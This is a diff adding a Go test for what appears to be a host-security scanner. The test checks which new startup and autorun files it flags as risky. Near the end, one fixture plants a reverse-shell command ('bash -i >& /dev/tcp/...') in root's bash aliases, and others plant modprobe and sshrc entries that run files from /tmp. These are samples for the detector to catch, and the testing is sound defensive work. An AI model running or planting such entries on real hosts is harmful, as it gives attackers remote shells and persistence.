@@ -98,3 +98,40 @@ func TestAutorunCollectorFailed(t *testing.T) {
 		t.Errorf("after a failed first look: %v", autorunFound(r))
 	}
 }
+
+// The startup places added later: ordinary files on a known host raise
+// nothing, risky ones do, and a later file is new.
+func TestUpgradeToMoreStartupPlaces(t *testing.T) {
+	st := openStore(t)
+	before := cleanFacts()
+	before.Host.Root = true
+	before.Files = append(before.Files, stockAutorun()...)
+	before.Files = append(before.Files, autorun("/etc/skel/.bashrc", "a", "x=1"), autorun("/home/a/.bashrc", "b", "x=2"))
+	savedByAnEarlierVersion(t, st, before)
+
+	f := before
+	f.Files = append(slices.Clone(before.Files),
+		autorun("/etc/skel/.bash_logout", "c", "clear"), autorun("/root/.bash_logout", "c", "clear"), autorun("/home/a/.bash_logout", "d", "clear -x"),
+		autorun("/home/a/.bash_aliases", "a", "alias sudo='sudo '", "alias t='cd /tmp/work'"),
+		autorun("/home/a/.ssh/rc", "a", "xauth -q -"), autorun("/etc/modules-load.d/k8s.conf", "a", "overlay"),
+		autorun("/etc/modprobe.d/cis.conf", "a", "install cramfs /bin/true"))
+	for i := 0; i < 2; i++ {
+		if r := scanWith(t, st, Meta{}, f); len(r.Findings) != 0 {
+			t.Fatalf("scan %d: %v", i, autorunFound(r))
+		}
+	}
+	f.Files = append(f.Files, autorun("/home/b/.bash_logout", "e", "clear"), autorun("/etc/modules-load.d/x.conf", "a", "x"), autorun("/etc/ssh/sshrc", "a", "/tmp/x"))
+	want := []string{"S4 medium /home/b/.bash_logout", "S7 high /etc/ssh/sshrc", "S7 medium /etc/modules-load.d/x.conf"}
+	if r := scanWith(t, st, Meta{}, f); !slices.Equal(autorunFound(r), want) {
+		t.Errorf("findings = %v, want %v", autorunFound(r), want)
+	}
+
+	// On the first look, only what is plainly risky.
+	st = openStore(t)
+	savedByAnEarlierVersion(t, st, before)
+	f.Files = append(f.Files, autorun("/root/.bash_aliases", "a", "bash -i >& /dev/tcp/203.0.113.1/4444"), autorun("/etc/modprobe.d/y.conf", "a", "install y /tmp/y"))
+	want = []string{"S4 high /root/.bash_aliases", "S7 high /etc/modprobe.d/y.conf", "S7 high /etc/ssh/sshrc"}
+	if r := scanWith(t, st, Meta{}, f); !slices.Equal(autorunFound(r), want) {
+		t.Errorf("first look = %v, want %v", autorunFound(r), want)
+	}
+}
